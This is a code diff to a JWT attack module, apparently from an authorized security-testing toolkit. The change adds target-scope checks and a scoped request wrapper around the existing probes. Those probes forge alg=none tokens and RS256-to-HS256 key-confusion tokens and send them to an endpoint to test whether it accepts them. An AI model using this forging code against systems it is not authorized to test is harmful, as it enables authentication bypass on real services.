@@ -29,7 +29,10 @@ import urllib.request
 import urllib.error
 from typing import Any, Dict, List, Optional, Tuple
 
-from .base import AttackResult, _result_error
+from .base import (
+    AttackResult, _result_error, check_target_scope,
+    safe_urlopen, scoped_program,
+)
 
 
 def _b64url_encode(data: bytes) -> str:
@@ -56,7 +59,7 @@ def _probe_token(endpoint: str, token: str, timeout: int = 10) -> Dict[str, Any]
     req = urllib.request.Request(endpoint, method="GET",
                                  headers={"Authorization": f"Bearer {token}"})
     try:
-        with urllib.request.urlopen(req, timeout=timeout) as resp:
+        with safe_urlopen(req, timeout=timeout) as resp:
             raw = resp.read()
             return {"status": resp.status, "len": len(raw),
                     "body_head": raw[:200].decode("utf-8", errors="replace")}
@@ -87,9 +90,13 @@ def run(target: str, opts: Dict[str, Any]) -> AttackResult:
     endpoint = opts.get("endpoint") or target
     pub_key  = opts.get("public_key")
     wordlist = opts.get("wordlist_path")
+    program  = opts.get("program")
 
     if not token:
         return _result_error("jwt", "token required")
+    scope_err = check_target_scope(endpoint, program)
+    if scope_err:
+        return _result_error("jwt", scope_err)
     try:
         header, payload, original_sig = _split_jwt(token)
     except ValueError as e:
@@ -102,22 +109,23 @@ def run(target: str, opts: Dict[str, Any]) -> AttackResult:
     findings: List[str] = []
     confidence_max = 0.0
 
-    # ── Probe 1: alg=none ─────────────────────────────────────────
-    forged_none = _forge_alg_none(payload)
-    none_resp   = _probe_token(endpoint, forged_none)
-    evidence.append({"probe": "alg_none", "forged": forged_none, **none_resp})
-    if 200 <= none_resp["status"] < 300:
-        findings.append("alg=none accepted")
-        confidence_max = max(confidence_max, 0.95)
+    with scoped_program(program):
+        # ── Probe 1: alg=none ─────────────────────────────────────────
+        forged_none = _forge_alg_none(payload)
+        none_resp   = _probe_token(endpoint, forged_none)
+        evidence.append({"probe": "alg_none", "forged": forged_none, **none_resp})
+        if 200 <= none_resp["status"] < 300:
+            findings.append("alg=none accepted")
+            confidence_max = max(confidence_max, 0.95)
 
-    # ── Probe 2: RS256 → HS256 confusion ──────────────────────────
-    if header.get("alg", "").upper().startswith("RS") and pub_key:
-        forged_hs = _forge_hs256_with_pubkey(payload, pub_key)
-        hs_resp   = _probe_token(endpoint, forged_hs)
-        evidence.append({"probe": "alg_confusion", "forged": forged_hs, **hs_resp})
-        if 200 <= hs_resp["status"] < 300:
-            findings.append("RS256→HS256 confusion accepted")
-            confidence_max = max(confidence_max, 0.93)
+        # ── Probe 2: RS256 → HS256 confusion ──────────────────────────
+        if header.get("alg", "").upper().startswith("RS") and pub_key:
+            forged_hs = _forge_hs256_with_pubkey(payload, pub_key)
+            hs_resp   = _probe_token(endpoint, forged_hs)
+            evidence.append({"probe": "alg_confusion", "forged": forged_hs, **hs_resp})
+            if 200 <= hs_resp["status"] < 300:
+                findings.append("RS256→HS256 confusion accepted")
+                confidence_max = max(confidence_max, 0.93)
 
     # ── Probe 3: weak-secret advisory ─────────────────────────────
     if header.get("alg", "").upper().startswith("HS"):
